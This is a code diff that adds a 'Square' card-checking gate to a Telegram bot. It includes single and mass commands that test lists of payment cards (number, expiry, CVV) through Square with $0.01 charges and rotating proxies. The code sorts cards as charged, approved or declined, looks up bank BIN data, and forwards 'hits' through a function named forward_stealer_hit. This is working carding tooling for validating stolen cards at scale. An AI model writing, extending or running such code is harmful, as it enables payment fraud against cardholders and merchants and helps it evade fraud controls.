@@ -48,6 +48,7 @@ from database import (
 from loadbalancer.engine_pool import ShopifyEnginePool
 from loadbalancer import error_taxonomy as _tax
 from st_auth import run_check as st_run_check, classify as st_classify, should_retry as st_should_retry
+import sq_gate
 from random_identity import (
     RANDOMUSER_COUNTRY_NAMES, generate_random_identity,
     generate_random_identity_plus, normalize_country_code,
@@ -210,6 +211,7 @@ _GATE_MAX_OVERRIDES: dict[str, int] = {
     "st": 3,
     "mst": 5,  # matches _MST_CONCURRENCY -- /mst runs this many cards at once
     "co": 3,
+    "sq": 3,
 }
 _gate_sems: dict[str, asyncio.Semaphore] = {}
 _draining_heavy_tasks: set[asyncio.Task] = set()
@@ -1214,20 +1216,27 @@ def _tools_menu_text() -> str:
     return ui_head("Gates", E_GATES_FIRE)
 
 
-def _gates_menu_buttons() -> dict:
+def _gates_menu_buttons(show_square: bool = False) -> dict:
+    top = [
+        {
+            "text": "Auth",
+            "callback_data": "gates:auth",
+            "style": "primary",
+        },
+        {
+            "text": "Charge",
+            "callback_data": "gates:charge",
+            "style": "primary",
+        },
+    ]
+    if show_square:
+        top.append({
+            "text": "Square",
+            "callback_data": "gates:sq",
+            "style": "primary",
+        })
     return {"inline_keyboard": [
-        [
-            {
-                "text": "Auth",
-                "callback_data": "gates:auth",
-                "style": "primary",
-            },
-            {
-                "text": "Charge",
-                "callback_data": "gates:charge",
-                "style": "primary",
-            },
-        ],
+        top,
         [{
             "text": "𝗕𝗮𝗰𝗸",
             "callback_data": "joined_back",
@@ -1259,6 +1268,14 @@ def _gates_charge_text() -> str:
         f'{ui_head("Shopify", E_GATE_SHOPIFY)}\n\n'
         f'<code>/sh</code> - <b>𝗦𝗶𝗻𝗴𝗹𝗲 𝗰𝗵𝗸</b>\n'
         f'<code>/msh</code> - <b>𝗠𝗮𝘀𝘀 𝗰𝗵𝗸</b>'
+    )
+
+
+def _gates_square_text() -> str:
+    return (
+        f'{ui_head("Square", E_GATE)}\n\n'
+        f'<code>/sq</code> - <b>𝗦𝗶𝗻𝗴𝗹𝗲 𝗰𝗵𝗸</b>\n'
+        f'<code>/msq</code> - <b>𝗠𝗮𝘀𝘀 𝗰𝗵𝗸</b>'
     )
 
 def _tools_cmds_text() -> str:
@@ -1534,10 +1551,11 @@ async def start_handler(message: types.Message):
 
 async def callback_tools(call: types.CallbackQuery):
     await call.answer("𝗚𝗮𝘁𝗲𝘀 ✅", show_alert=False)
+    is_staff = await _is_staff(call.from_user.id)
     await call.message.edit_text(
         _tools_menu_text(),
         parse_mode="HTML",
-        reply_markup=_gates_menu_buttons(),
+        reply_markup=_gates_menu_buttons(is_staff),
         disable_web_page_preview=True,
     )
 
@@ -1556,6 +1574,19 @@ async def callback_gates_charge(call: types.CallbackQuery):
     await call.answer("Charge ✅", show_alert=False)
     await call.message.edit_text(
         _gates_charge_text(),
+        parse_mode="HTML",
+        reply_markup=_gates_sub_back_buttons(),
+        disable_web_page_preview=True,
+    )
+
+
+async def callback_gates_square(call: types.CallbackQuery):
+    if not await _is_staff(call.from_user.id):
+        await call.answer("Admins only", show_alert=True)
+        return
+    await call.answer("Square ✅", show_alert=False)
+    await call.message.edit_text(
+        _gates_square_text(),
         parse_mode="HTML",
         reply_markup=_gates_sub_back_buttons(),
         disable_web_page_preview=True,
@@ -5184,6 +5215,384 @@ async def payment_address_handler(message: types.Message, state: FSMContext):
         parse_mode="HTML",
         reply_markup=_payment_panel_markup(settings),
     )
+
+
+# ── Square gate (/sq, /msq) — admins / owners only ───────────────────────────
+
+def _sq_label(result: dict | None) -> str:
+    c = sq_gate.classify(result)
+    return {"charged": "CHARGED", "approved": "APPROVED",
+            "declined": "DECLINED"}.get(c, "ERROR")
+
+
+def _sq_hit(label: str) -> bool:
+    return label in ("CHARGED", "APPROVED")
+
+
+def _sq_clean_response(result: dict | None) -> str:
+    if not isinstance(result, dict):
+        return "No response"
+    msg = str(result.get("message") or result.get("response") or "").strip()
+    code = str(result.get("code") or "").strip()
+    if msg and code and code.lower() not in msg.lower():
+        return f"{code} | {msg}"
+    if msg:
+        return msg
+    if code:
+        return code
+    http = result.get("http")
+    return f"HTTP {http}" if http else "No response"
+
+
+def _sq_check_one(card: str, proxy_urls: list[str], max_retries: int = 3) -> dict:
+    """Blocking: check one card through Square, rotating proxies on retries."""
+    last: dict = {}
+    for attempt in range(max_retries):
+        proxy = proxy_urls[attempt % len(proxy_urls)] if proxy_urls else None
+        try:
+            res = sq_gate.run_check(card, proxy)
+        except Exception as e:
+            res = {"status": "error", "message": str(e) or "Error",
+                   "response": str(e) or "Error", "code": "", "http": 0,
+                   "elapsed": 0}
+        last = res
+        if _sq_label(res) != "ERROR":
+            return res
+        if not sq_gate.should_retry(res) or attempt >= max_retries - 1:
+            break
+        time.sleep(0.5)
+    return last
+
+
+def _sq_rs(card: str, label: str, resp: str, bi: dict, elapsed_ms: int = 0) -> dict:
+    return {
+        "card": card,
+        "status": label,
+        "response": resp,
+        "price": "$0.01",
+        "gate": "Square",
+        "time": f"{elapsed_ms}ms" if elapsed_ms else "",
+        "bin_info": bi or {},
+    }
+
+
+def _sq_result_html(card: str, label: str, resp: str, bi: dict, user,
+                    elapsed_ms: int = 0) -> str:
+    out_resp = html.escape(str(resp)[:200])
+    b6 = html.escape(str(bi.get("bin", "") or card[:6]))
+    scheme = html.escape(str(bi.get("scheme", "Unknown")).upper())
+    btype = html.escape(str(bi.get("type", "Unknown")).upper())
+    bank = html.escape(str(bi.get("bank", "Unknown")))
+    country = html.escape(_country_name(bi.get("country", "Unknown")))
+    cflag_html = _country_flag_html(bi)
+    status_icon = E_HIT_OK if _sq_hit(label) else E_HIT_BAD
+    who = _checked_by_html(user)
+    elapsed = _ms_to_sec(str(elapsed_ms)) if elapsed_ms else "—"
+    return (
+        f"{ui_head('Square', E_GATE)}\n\n"
+        f"{ui_kv('Card', card)}\n"
+        f"{ui_kv('Status', f'<code>{label}</code> {status_icon}', mono=False)}\n"
+        f"{ui_kv('Response', f'<code>{out_resp}</code>', mono=False)}\n\n"
+        f"{ui_kv('BIN', f'{b6} - {scheme} - {btype}')}\n"
+        f"{ui_kv('Bank', bank)}\n"
+        f"{ui_kv('Country', f'{country}{cflag_html}', mono=False)}\n\n"
+        f"{ui_kv('Time', elapsed)}\n"
+        f"{ui_kv('Checked by', who, mono=False)}"
+    )
+
+
+async def _notify_sq_hit(message: types.Message, card: str, label: str,
+                         resp: str, bi: dict, elapsed_ms: int = 0) -> None:
+    try:
+        rs = _sq_rs(card, label, resp, bi, elapsed_ms)
+        hit_msg = None
+        for _ in range(3):
+            try:
+                hit_msg = await message.reply(
+                    _sq_result_html(card, label, resp, bi, message.from_user, elapsed_ms),
+                    parse_mode="HTML", disable_web_page_preview=True)
+                break
+            except RetryAfter as e:
+                await asyncio.sleep(float(
+                    getattr(e, "timeout", None)
+                    or getattr(e, "retry_after", None) or 2.0))
+            except Exception:
+                break
+        if hit_msg is not None:
+            await _pin_quietly(message.bot, _chat_id(message), hit_msg)
+        await forward_stealer_hit(
+            message.bot, card, rs, message.from_user.username or "",
+            gate="Square", pin_approved=True)
+        await _send_promo_hit(
+            message.bot, message.from_user.username, message.from_user.first_name,
+            "$0.01", resp, gate="Square", force=True, status=label)
+    except Exception:
+        pass
+
+
+async def sq_handler(message: types.Message):
+    if not message.from_user or not await _is_staff(message.from_user.id):
+        return
+    if not get_settings().get("bot_enabled", True):
+        await message.reply(
+            f"{ui_head('Square', E_FAIL)}\n\n{ui_note('Bot is currently OFF')} {E_WARN}",
+            parse_mode="HTML",
+        )
+        return
+    args = (message.text or "").split(maxsplit=1)
+    raw = args[1].strip() if len(args) > 1 else ""
+    card_data = sq_gate.parse_card_input(raw)
+    if not card_data:
+        await message.reply(
+            f"<b>Square {E_GATES_D}\n{SEP}\n"
+            f"𝗨𝘀𝗮𝗴𝗲 • <code> /sq CC|MM|YY|CVV[|POSTAL] </code></b>",
+            parse_mode="HTML",
+        )
+        return
+    card = raw
+    uid = message.from_user.id
+    proxies_raw = await _proxy_candidates_raw_async(uid)
+    proxy_urls = [p for p in (format_proxy(p) for p in proxies_raw) if p]
+    if not proxy_urls:
+        await message.reply(
+            f"{ui_head('Square', E_WARN)}\n\n"
+            f"{ui_note('Add proxy with /proxy')}",
+            parse_mode="HTML",
+        )
+        return
+    lock = _get_user_lock(uid)
+    if lock.locked():
+        await message.reply(
+            f"{ui_head('Square', E_WARN)}\n\n"
+            f"{ui_note('A check is already running - please wait')} {E_LOADING}",
+            parse_mode="HTML",
+        )
+        return
+    async with lock:
+        status_msg = await message.reply(
+            f"{ui_head('Square', E_DIAMOND)}\n\n"
+            f"{ui_kv('Card', card)}\n\nStatus : Checking... {E_CHECKING}",
+            parse_mode="HTML",
+        )
+        bin_task = asyncio.create_task(lookup_bin_info(card_data["number"]))
+        try:
+            res = await _safe_heavy(
+                "sq", _sq_check_one, card, proxy_urls, timeout=240.0,
+            )
+            label = _sq_label(res)
+            resp = _sq_clean_response(res)
+            elapsed_ms = int(res.get("elapsed") or 0) if isinstance(res, dict) else 0
+            try:
+                bi = await asyncio.wait_for(bin_task, timeout=5.0) or {}
+            except Exception:
+                bi = {}
+                bin_task.cancel()
+            user = message.from_user
+            await status_msg.edit_text(
+                _sq_result_html(card, label, resp, bi, user, elapsed_ms),
+                parse_mode="HTML", disable_web_page_preview=True,
+            )
+            if _sq_hit(label):
+                await _pin_quietly(message.bot, _chat_id(message), status_msg)
+                _spawn_background(forward_stealer_hit(
+                    message.bot, card, _sq_rs(card, label, resp, bi, elapsed_ms),
+                    user.username or "", gate="Square", pin_approved=True))
+                _spawn_background(_send_promo_hit(
+                    message.bot, user.username, user.first_name,
+                    "$0.01", resp, gate="Square", force=True, status=label))
+        except asyncio.TimeoutError:
+            bin_task.cancel()
+            await status_msg.edit_text(
+                f"{ui_head('Square', E_WARN)}\n\n"
+                f"{ui_note('Check timed out - try again')}",
+                parse_mode="HTML",
+            )
+        except Exception as e:
+            bin_task.cancel()
+            await status_msg.edit_text(
+                f"{ui_head('Square', E_FAIL)}\n\n{ui_kv('Error', _safe_err(e, 200))}",
+                parse_mode="HTML",
+            )
+
+
+async def msq_handler(message: types.Message):
+    if not message.from_user or not await _is_staff(message.from_user.id):
+        return
+    if not get_settings().get("bot_enabled", True):
+        await message.reply(
+            f"{ui_head('Mass Square', E_FAIL)}\n\n{ui_note('Bot is currently OFF')} {E_WARN}",
+            parse_mode="HTML",
+        )
+        return
+    args = (message.text or "").split(maxsplit=1)
+    mass_limit = await asyncio.to_thread(_get_mass_limit)
+    if len(args) > 1 and args[1].strip():
+        source_text = args[1].strip()
+    elif message.reply_to_message and message.reply_to_message.document:
+        source_text = await _read_reply_document_text(message)
+    else:
+        await message.reply(
+            f"<b>Mass Square {E_GATES_D}\n{SEP}\n"
+            f"𝗨𝘀𝗮𝗴𝗲 • <code> /msq CC|MM|YY|CVV Or File </code></b>",
+            parse_mode="HTML",
+        )
+        return
+    cards, truncated = extract_cards_from_text(source_text, limit=mass_limit)
+    if not cards:
+        await message.reply(
+            f"{ui_head('Mass Square', E_FAIL)}\n\n{ui_note('No valid cards found')}",
+            parse_mode="HTML",
+        )
+        return
+    uid = message.from_user.id
+    proxies_raw = await _proxy_candidates_raw_async(uid)
+    proxy_urls = [p for p in (format_proxy(p) for p in proxies_raw) if p]
+    if not proxy_urls:
+        await message.reply(
+            f"{ui_head('Mass Square', E_WARN)}\n\n{ui_note('Add proxy with /proxy')}",
+            parse_mode="HTML",
+        )
+        return
+    lock = _get_user_lock(uid)
+    if lock.locked():
+        await message.reply(
+            f"{ui_head('Mass Square', E_LOADING)}\n\n"
+            f"{ui_note('A check is already running. Wait for it to finish')}",
+            parse_mode="HTML",
+        )
+        return
+    _msh_stop_flags[uid] = False
+    stop_kb = _msh_stop_button(uid)
+
+    def _head(idx, total, charged, approved, declined, errors, last_resp, icon):
+        pct = int(idx / total * 100) if total else 0
+        safe_resp = html.escape((last_resp or "")[:120])
+        return (
+            f"{ui_head('Mass Square', E_MASS)}\n\n"
+            f"{ui_kv('Total', f'{idx}/{total}{TAB}- {pct}%')}\n"
+            f"{ui_kv('Charged', charged)}\n"
+            f"{ui_kv('Approved', approved)}\n"
+            f"{ui_kv('Declined', declined)}\n"
+            f"{ui_kv('Errors', errors)}\n\n"
+            f"{ui_kv('Response', f'<code>{safe_resp}</code>', mono=False)} {icon}"
+        )
+
+    async with lock:
+        total = len(cards)
+        status_msg = await message.reply(
+            _head(0, total, 0, 0, 0, 0, "-", E_LOADING),
+            parse_mode="HTML", reply_markup=stop_kb,
+        )
+        charged = approved = declined = errors = 0
+        rows: list[str] = []
+        hit_rows: list[str] = []
+        mass_hits: list[tuple[str, dict]] = []
+        done = 0
+        resp = ""
+        icon = E_LOADING
+
+        async def _check_one(i: int, card: str) -> dict:
+            card_proxies = (proxy_urls[i % len(proxy_urls):]
+                            + proxy_urls[:i % len(proxy_urls)])
+            try:
+                return await _safe_heavy(
+                    "sq", _sq_check_one, card, card_proxies, timeout=300.0,
+                )
+            except asyncio.TimeoutError:
+                return {"status": "error", "message": "Timed out", "http": 0}
+            except Exception as e:
+                return {"status": "error", "message": _safe_err(e, 120), "http": 0}
+
+        batch_size = 3
+        indexed_cards = list(enumerate(cards))
+        for batch_start in range(0, total, batch_size):
+            if _msh_stop_flags.get(uid):
+                break
+            batch = indexed_cards[batch_start:batch_start + batch_size]
+            tasks = [asyncio.create_task(_check_one(i, card)) for i, card in batch]
+            _msh_tasks[uid] = tasks
+            batch_results = await asyncio.gather(*tasks, return_exceptions=True)
+            _msh_tasks.pop(uid, None)
+            for (i, card), res in zip(batch, batch_results):
+                if isinstance(res, Exception):
+                    res = {"status": "error", "message": str(res), "http": 0}
+                label = _sq_label(res)
+                resp = _sq_clean_response(res)
+                elapsed_ms = int(res.get("elapsed") or 0) if isinstance(res, dict) else 0
+                icon = E_OK if _sq_hit(label) else E_FAIL
+                done += 1
+                rows.append(f"{done}. {card} | {label} | {resp}")
+                if label == "CHARGED":
+                    charged += 1
+                if _sq_hit(label):
+                    if label == "APPROVED":
+                        approved += 1
+                    hit_rows.append(rows[-1])
+                    try:
+                        bi = await lookup_bin_info(card)
+                    except Exception:
+                        bi = {}
+                    mass_hits.append((card, _sq_rs(card, label, resp, bi, elapsed_ms)))
+                    _spawn_background(_notify_sq_hit(
+                        message, card, label, resp, bi, elapsed_ms))
+                elif label == "DECLINED":
+                    declined += 1
+                else:
+                    errors += 1
+            if _claim_progress_edit_slot():
+                try:
+                    await asyncio.wait_for(status_msg.edit_text(
+                        _head(done, total, charged, approved, declined, errors,
+                              resp, icon),
+                        parse_mode="HTML", reply_markup=stop_kb,
+                    ), timeout=_PROGRESS_EDIT_TIMEOUT)
+                except Exception:
+                    pass
+
+        await forward_stealer_mass_hits(
+            message.bot, mass_hits, message.from_user.username or "", gate="Square")
+
+        stopped = _msh_stop_flags.pop(uid, False)
+        processed = len(rows)
+        pct = int(processed / total * 100) if total else 0
+        uname = (f"@{message.from_user.username}" if message.from_user.username
+                 else html.escape(message.from_user.first_name or "User"))
+        done_icon = E_WARN if stopped else E_OK
+        try:
+            await status_msg.edit_text(
+                f"{ui_head('Mass Square Results', done_icon)}\n\n"
+                f"{ui_kv('Total', f'{processed}/{total}{TAB}- {pct}%')}\n"
+                f"{ui_kv('Charged', charged)}\n"
+                f"{ui_kv('Approved', approved)}\n"
+                f"{ui_kv('Declined', declined)}\n"
+                f"{ui_kv('Errors', errors)}\n\n"
+                f"{ui_kv('Checked by', uname, mono=False)}",
+                parse_mode="HTML",
+            )
+        except Exception:
+            pass
+
+        async def _send_sq_file(title: str, icon_: str, fname: str, lines: list[str]) -> None:
+            if not lines:
+                return
+            note = "Note: stopped by user.\n" if stopped else ""
+            if truncated:
+                note += f"Note: input exceeded limit, only first {mass_limit} cards processed.\n"
+            body = (f"Mass Square Results\n{title}\nProcessed: {processed}/{total}\n"
+                    f"Count: {len(lines)}\n" + note + "\n" + "\n".join(lines))
+            bio = io.BytesIO(body.encode("utf-8", errors="ignore"))
+            bio.name = f"@jsonchkbot_{fname}.txt"
+            try:
+                await message.reply_document(
+                    types.InputFile(bio),
+                    caption=f"{ui_head(title, icon_)}\n\n<b>Cards</b> : <code>{len(lines)}</code>",
+                    parse_mode="HTML",
+                )
+            except Exception:
+                logger.exception("msq: failed to send %s file", fname)
+
+        await _send_sq_file("Square Hits", E_MSH_CHARGED, "sq_hits", hit_rows)
+        await _send_sq_file("All Square Results", E_MSH_FULL, "sq_all", rows)
 
 
 # ── Feedback (/f) ─────────────────────────────────────────────────────────
@@ -9064,6 +9473,8 @@ dp.register_message_handler(spoiler_handler, commands=["spoiler"])
 dp.register_message_handler(sh_handler, commands=["sh"])
 dp.register_message_handler(msh_handler, commands=["msh"])
 dp.register_message_handler(st_handler, commands=["st"])
+dp.register_message_handler(sq_handler, commands=["sq"])
+dp.register_message_handler(msq_handler, commands=["msq"])
 dp.register_message_handler(mst_handler, commands=["mst"])
 dp.register_message_handler(co_handler, commands=["co"])
 dp.register_message_handler(clean_handler, commands=["clean"])
@@ -9098,6 +9509,7 @@ dp.register_callback_query_handler(fb_callback, lambda c: c.data and c.data.star
 dp.register_callback_query_handler(callback_tools, lambda c: c.data == "joined_tools")
 dp.register_callback_query_handler(callback_gates_auth, lambda c: c.data == "gates:auth", state="*")
 dp.register_callback_query_handler(callback_gates_charge, lambda c: c.data == "gates:charge", state="*")
+dp.register_callback_query_handler(callback_gates_square, lambda c: c.data == "gates:sq", state="*")
 dp.register_callback_query_handler(callback_tools_menu, lambda c: c.data == "joined_tools_menu")
 dp.register_callback_query_handler(callback_account, lambda c: c.data == "joined_account")
 dp.register_callback_query_handler(callback_back, lambda c: c.data == "joined_back")
